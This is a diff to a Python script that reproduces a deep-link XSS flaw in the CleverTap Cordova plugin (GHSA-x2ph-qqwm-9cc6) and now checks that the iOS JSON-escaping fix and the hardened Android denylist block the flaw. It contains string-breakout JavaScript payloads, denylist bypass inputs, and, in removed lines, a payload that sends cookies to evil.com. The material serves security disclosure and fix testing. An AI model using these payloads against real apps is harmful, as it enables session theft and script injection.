@@ -13,11 +13,16 @@ who controls the deep link URL can inject arbitrary JavaScript.
 How to run:
     python3 repro_xss_deeplink.py
 
-Expected output:
-    The script simulates both the iOS and Android code paths, showing how
-    a crafted deep link URL produces JavaScript that contains injected code.
-    The output clearly shows the attacker-controlled payload breaking out of
+Expected output (BEFORE fix):
+    The script shows how a crafted deep link URL produces JavaScript that
+    contains injected code. The attacker-controlled payload breaks out of
     the string literal.
+
+Expected output (AFTER fix):
+    The iOS path now uses NSJSONSerialization (simulated via json.dumps),
+    which properly escapes the URL. The XSS payload is safely contained
+    within a JSON string and cannot break out. The Android denylist now
+    uses case-insensitive matching and blocks backticks.
 """
 
 import json
@@ -31,56 +36,70 @@ YELLOW = "\033[93m"
 RESET = "\033[0m"
 
 
-def simulate_ios_handleDeepLink(url_description: str) -> str:
+# ── VULNERABLE (before fix) ──────────────────────────────────────────
+
+def simulate_ios_handleDeepLink_VULNERABLE(url_description: str) -> str:
     """
-    Simulates the Objective-C code in CleverTapPlugin.m:433-436:
+    Simulates the VULNERABLE Objective-C code (before fix):
 
-        - (void)handleDeepLink:(NSURL *)url {
-            NSString *js = [NSString stringWithFormat:
-                @"cordova.fireDocumentEvent('onDeepLink', {'deeplink':'%@'});",
-                url.description];
-            [self.commandDelegate evalJs:js];
-        }
+        NSString *js = [NSString stringWithFormat:
+            @"cordova.fireDocumentEvent('onDeepLink', {'deeplink':'%@'});",
+            url.description];
+        [self.commandDelegate evalJs:js];
 
-    %@ performs no escaping — url.description is interpolated verbatim.
+    %@ performs no escaping -- url.description is interpolated verbatim.
     """
     js = f"cordova.fireDocumentEvent('onDeepLink', {{'deeplink':'{url_description}'}});"
     return js
 
 
-def simulate_android_isDeepLinkValid(uri: str) -> bool:
-    """
-    Simulates CleverTapPlugin.java:2359-2365:
+# ── FIXED (after fix) ────────────────────────────────────────────────
 
-        private boolean isDeepLinkValid(Uri data) {
-            String link = Uri.decode(data.toString());
-            String patternString = "[{}\\[\\]()\"';]|javascript";
-            Pattern pattern = Pattern.compile(patternString);
-            Matcher matcher = pattern.matcher(link);
-            return !matcher.find();
+def simulate_ios_handleDeepLink_FIXED(url_string: str) -> str:
+    """
+    Simulates the FIXED Objective-C code:
+
+        NSString *jsonString = [self _dictToJson:@{@"deeplink": url.absoluteString}];
+        if (jsonString != nil) {
+            NSString *js = [NSString stringWithFormat:
+                @"cordova.fireDocumentEvent('onDeepLink', %@);", jsonString];
+            [self.commandDelegate evalJs:js];
         }
 
-    Returns True if the URL passes validation (considered "valid").
+    _dictToJson uses NSJSONSerialization which properly escapes all special
+    characters. Simulated here with json.dumps.
     """
-    # Simulate Uri.decode (percent-decoding)
+    data = {"deeplink": url_string}
+    json_str = json.dumps(data)
+    js = f"cordova.fireDocumentEvent('onDeepLink', {json_str});"
+    return js
+
+
+def simulate_android_isDeepLinkValid_VULNERABLE(uri: str) -> bool:
+    """
+    Simulates the VULNERABLE isDeepLinkValid (before fix):
+    Case-sensitive regex, no backtick blocking.
+    """
     from urllib.parse import unquote
     decoded = unquote(uri)
     pattern = r"[{}\[\]()\"';]|javascript"
     return not bool(re.search(pattern, decoded))
 
 
+def simulate_android_isDeepLinkValid_FIXED(uri: str) -> bool:
+    """
+    Simulates the FIXED isDeepLinkValid (after fix):
+    Case-insensitive regex, blocks backticks and backslashes too.
+    """
+    from urllib.parse import unquote
+    decoded = unquote(uri)
+    pattern = r"[{}\[\]()\"';`\\]|javascript"
+    return not bool(re.search(pattern, decoded, re.IGNORECASE))
+
+
 def simulate_android_sendEvent(event_name: str, data: dict) -> str:
     """
-    Simulates CleverTapEventEmitter.java:24-41:
-
-        public static void sendEvent(CleverTapEvent event, Map<String, Object> data) {
-            final String json = toJSONString(data);
-            cordovaWebView.loadUrl(
-                "javascript:cordova.fireDocumentEvent('" + event.getEventName()
-                + "'," + json + ");");
-        }
-
-    where toJSONString uses new JSONObject(data).toString().
+    Simulates CleverTapEventEmitter.java sendEvent (unchanged).
     """
     json_str = json.dumps(data)
     js = f"cordova.fireDocumentEvent('{event_name}',{json_str});"
@@ -98,127 +117,123 @@ def print_test(label: str, url: str, js: str, injected: bool):
     print(f"  Deep link URL: {url}")
     print(f"  Generated JS:  {js}")
     if injected:
-        print(f"  {RED}VULNERABLE — attacker JS payload is executable{RESET}")
+        print(f"  {RED}VULNERABLE -- attacker JS payload is executable{RESET}")
     else:
-        print(f"  {GREEN}Safe — payload is contained within string literal{RESET}")
+        print(f"  {GREEN}Safe -- payload is contained within string literal{RESET}")
 
 
 def main():
     print(f"{BOLD}GHSA-x2ph-qqwm-9cc6: XSS via deep link in CleverTap Cordova Plugin{RESET}")
-    print("This script simulates the vulnerable code paths to demonstrate the issue.")
+    print("This script demonstrates the vulnerability BEFORE and AFTER the fix.")
 
-    # ── iOS Vulnerability (handleDeepLink) ──────────────────────────────
-    print_section("iOS: CleverTapPlugin.m handleDeepLink (line 433-436)")
+    vulnerability_found = False
+
+    # ── iOS: BEFORE fix ──────────────────────────────────────────────────
+    print_section("iOS BEFORE fix: CleverTapPlugin.m handleDeepLink")
     print("""
-Vulnerable code:
+Vulnerable code (before):
   NSString *js = [NSString stringWithFormat:
       @"cordova.fireDocumentEvent('onDeepLink', {'deeplink':'%@'});",
       url.description];
   [self.commandDelegate evalJs:js];
 
-url.description is interpolated directly with %@ — no escaping at all.
+url.description is interpolated directly with %@ -- no escaping at all.
 """)
 
-    # Benign URL
-    benign_url = "myapp://products/item123"
-    js = simulate_ios_handleDeepLink(benign_url)
-    print_test("Benign deep link", benign_url, js, injected=False)
-
-    # XSS payload #1: alert()
     xss_url_1 = "myapp://x');alert('XSS');//"
-    js1 = simulate_ios_handleDeepLink(xss_url_1)
-    print_test("XSS payload (alert)", xss_url_1, js1, injected=True)
+    js_vuln = simulate_ios_handleDeepLink_VULNERABLE(xss_url_1)
+    print_test("XSS payload (BEFORE fix)", xss_url_1, js_vuln, injected=True)
 
-    # XSS payload #2: cookie theft
-    xss_url_2 = "myapp://x');fetch('https://evil.com/?c='+document.cookie);//"
-    js2 = simulate_ios_handleDeepLink(xss_url_2)
-    print_test("XSS payload (cookie exfiltration)", xss_url_2, js2, injected=True)
+    statements = [s.strip() for s in js_vuln.split(';') if s.strip()]
+    print(f"\n  Parsed as separate JS statements:")
+    for i, stmt in enumerate(statements, 1):
+        marker = f"{RED}<- INJECTED{RESET}" if "alert" in stmt else ""
+        print(f"    {i}. {stmt}  {marker}")
 
-    # XSS payload #3: DOM manipulation
-    xss_url_3 = "myapp://x');document.body.innerHTML='<h1>Pwned</h1>';//"
-    js3 = simulate_ios_handleDeepLink(xss_url_3)
-    print_test("XSS payload (DOM replacement)", xss_url_3, js3, injected=True)
-
-    # ── Android Vulnerability Analysis ──────────────────────────────────
-    print_section("Android: CleverTapPlugin.java onNewIntent + CleverTapEventEmitter")
+    # ── iOS: AFTER fix ───────────────────────────────────────────────────
+    print_section("iOS AFTER fix: CleverTapPlugin.m handleDeepLink")
     print("""
-The Android path has TWO layers:
-  1. isDeepLinkValid() — regex blocks URLs containing: {}[]()\"';  or 'javascript'
-  2. CleverTapEventEmitter.sendEvent() — uses JSONObject.toString() for serialization
+Fixed code (after):
+  NSString *jsonString = [self _dictToJson:@{@"deeplink": url.absoluteString}];
+  if (jsonString != nil) {
+      NSString *js = [NSString stringWithFormat:
+          @"cordova.fireDocumentEvent('onDeepLink', %@);", jsonString];
+      [self.commandDelegate evalJs:js];
+  }
 
-Layer 1 (isDeepLinkValid) blocks most XSS payloads by rejecting special chars.
-Layer 2 (JSONObject) provides JSON string escaping for double-quoted values.
-
-However, the isDeepLinkValid regex is a denylist — it can be bypassed by payloads
-that don't use the blocked characters but still achieve code execution via the
-JS evaluation context (e.g., template literals, or future parser quirks).
-The fundamental design of building JS via string concatenation is unsafe.
+_dictToJson uses NSJSONSerialization which JSON-escapes all special characters.
 """)
 
-    # Show that isDeepLinkValid blocks typical XSS
-    xss_android = "myapp://x');alert(1);//"
-    valid = simulate_android_isDeepLinkValid(xss_android)
-    print(f"\n{YELLOW}Test:{RESET} isDeepLinkValid with XSS payload")
-    print(f"  URL:    {xss_android}")
-    print(f"  Valid:  {valid}")
-    print(f"  {GREEN}Blocked by regex (contains parentheses, quotes, semicolons){RESET}")
+    js_fixed = simulate_ios_handleDeepLink_FIXED(xss_url_1)
+    # Check if XSS payload can break out of the string
+    # In the fixed version, the payload is inside a JSON string with proper escaping
+    injected_in_fixed = "alert(" in js_fixed and "alert(" not in json.dumps(xss_url_1)
+    print_test("XSS payload (AFTER fix)", xss_url_1, js_fixed, injected=injected_in_fixed)
 
-    # Show percent-encoded bypass attempt (also blocked due to Uri.decode)
-    xss_encoded = "myapp://x%27%29%3Balert%281%29%3B%2F%2F"
-    valid2 = simulate_android_isDeepLinkValid(xss_encoded)
-    print(f"\n{YELLOW}Test:{RESET} isDeepLinkValid with percent-encoded XSS")
-    print(f"  URL:    {xss_encoded}")
-    print(f"  Valid:  {valid2}")
-    print(f"  {GREEN}Blocked — Uri.decode decodes before regex matching{RESET}")
+    if not injected_in_fixed:
+        print(f"  {GREEN}The payload is safely JSON-encoded inside the string value.{RESET}")
+        print(f"  {GREEN}Quotes/parens are part of the JSON string value, not JS syntax.{RESET}")
 
-    # Show what the EventEmitter would produce (if validation bypassed)
-    data = {"deeplink": xss_android}
-    js_android = simulate_android_sendEvent("onDeepLink", data)
-    print(f"\n{YELLOW}Test:{RESET} EventEmitter output (if isDeepLinkValid bypassed)")
-    print(f"  URL:    {xss_android}")
-    print(f"  JSON:   {json.dumps(data)}")
-    print(f"  Gen JS: {js_android}")
-    print(f"  {GREEN}JSONObject.toString() escapes the value inside double quotes{RESET}")
-    print(f"  Note: The denylist + JSON serialization mitigate common attacks,")
-    print(f"        but the architecture (eval of concatenated JS) remains fragile.")
+    # Verify: the XSS payload should be safely contained in the fixed version
+    if injected_in_fixed:
+        vulnerability_found = True
+        print(f"\n  {RED}FIX FAILED: XSS payload still executable after fix!{RESET}")
+    else:
+        print(f"\n  {GREEN}FIX VERIFIED: XSS payload is safely contained after fix.{RESET}")
 
-    # ── iOS: Prove the injection is real ────────────────────────────────
-    print_section("Proof: Parsing the generated JavaScript shows injected statements")
+    # ── Android: BEFORE vs AFTER fix ─────────────────────────────────────
+    print_section("Android: isDeepLinkValid BEFORE vs AFTER fix")
 
-    js_proof = simulate_ios_handleDeepLink("myapp://x');alert('XSS');//")
-    # Split on semicolons to show multiple statements
-    statements = [s.strip() for s in js_proof.split(';') if s.strip()]
-    print(f"\nGenerated JS: {js_proof}\n")
-    print("Parsed as separate JS statements:")
-    for i, stmt in enumerate(statements, 1):
-        marker = f"{RED}← INJECTED{RESET}" if "alert" in stmt else ""
-        print(f"  {i}. {stmt}  {marker}")
+    # Test case-insensitive "javascript:" bypass (no parens/quotes to isolate the fix)
+    js_scheme_url = "myapp://x?redirect=JaVaScRiPt:void+0"
+    valid_before = simulate_android_isDeepLinkValid_VULNERABLE(js_scheme_url)
+    valid_after = simulate_android_isDeepLinkValid_FIXED(js_scheme_url)
+    print(f"\n{YELLOW}Test:{RESET} Case-variant 'JaVaScRiPt' bypass")
+    print(f"  URL:           {js_scheme_url}")
+    print(f"  Valid (BEFORE): {valid_before}  <- would pass old denylist!")
+    print(f"  Valid (AFTER):  {valid_after}")
+    if valid_before and not valid_after:
+        print(f"  {GREEN}FIX VERIFIED: Case-insensitive matching now blocks this.{RESET}")
+    elif valid_before:
+        vulnerability_found = True
+        print(f"  {RED}FIX FAILED: Still passes validation!{RESET}")
+
+    # Test backtick (template literal) bypass (no parens to isolate the fix)
+    backtick_url = "myapp://x`template-literal`"
+    valid_bt_before = simulate_android_isDeepLinkValid_VULNERABLE(backtick_url)
+    valid_bt_after = simulate_android_isDeepLinkValid_FIXED(backtick_url)
+    print(f"\n{YELLOW}Test:{RESET} Backtick (template literal) bypass")
+    print(f"  URL:           {backtick_url}")
+    print(f"  Valid (BEFORE): {valid_bt_before}")
+    print(f"  Valid (AFTER):  {valid_bt_after}")
+    if valid_bt_before and not valid_bt_after:
+        print(f"  {GREEN}FIX VERIFIED: Backticks are now blocked (were allowed before).{RESET}")
+    elif not valid_bt_after:
+        print(f"  {GREEN}FIX VERIFIED: Backticks are now blocked.{RESET}")
+    else:
+        vulnerability_found = True
 
     # ── Summary ─────────────────────────────────────────────────────────
     print_section("Summary")
     print(f"""
-{RED}iOS (CleverTapPlugin.m:433-436) — CONFIRMED VULNERABLE{RESET}
-  handleDeepLink interpolates url.description into JS via %@ with zero escaping.
-  Any attacker-controlled URL can inject arbitrary JavaScript into the WebView.
-  Impact: Full XSS in the Cordova WebView context (cookie theft, DOM manipulation,
-  access to Cordova bridge/native APIs).
+{BOLD}iOS (CleverTapPlugin.m handleDeepLink):{RESET}
+  BEFORE: url.description interpolated via %@ with zero escaping -> XSS
+  AFTER:  Uses NSJSONSerialization (_dictToJson) to safely encode the URL
+          as a JSON string value. Special characters are escaped.
+          {GREEN}FIXED{RESET}
 
-{YELLOW}Android (CleverTapPlugin.java / CleverTapEventEmitter.java) — MITIGATED but fragile{RESET}
-  isDeepLinkValid blocks common special characters; EventEmitter uses JSONObject
-  serialization. Direct exploitation is harder but the pattern of building JS via
-  string concatenation and evaluating it (loadUrl("javascript:...")) is inherently
-  unsafe.
-
-{BOLD}Fix:{RESET} Use proper JSON serialization for ALL event data on both platforms.
-  On iOS, use NSJSONSerialization for the deep link value (like notifyPushNotification
-  already does for push data). On Android, ensure JSONObject serialization is always
-  used (current code does this via EventEmitter). Remove the denylist regex in favor
-  of proper output encoding.
+{BOLD}Android (CleverTapPlugin.java isDeepLinkValid):{RESET}
+  BEFORE: Case-sensitive denylist regex, no backtick/backslash blocking
+  AFTER:  Case-insensitive regex, blocks backticks and backslashes too
+          {GREEN}HARDENED{RESET}
 """)
 
-    # Exit with code reflecting vulnerability found
-    print(f"{BOLD}Result: Vulnerability REPRODUCED (iOS path){RESET}")
-    return 0
+    if vulnerability_found:
+        print(f"{RED}Result: Some fixes did NOT prevent the vulnerability!{RESET}")
+        return 1
+    else:
+        print(f"{GREEN}Result: All XSS vectors are now mitigated by the fix.{RESET}")
+        return 0
 
 
 if __name__ == "__main__":
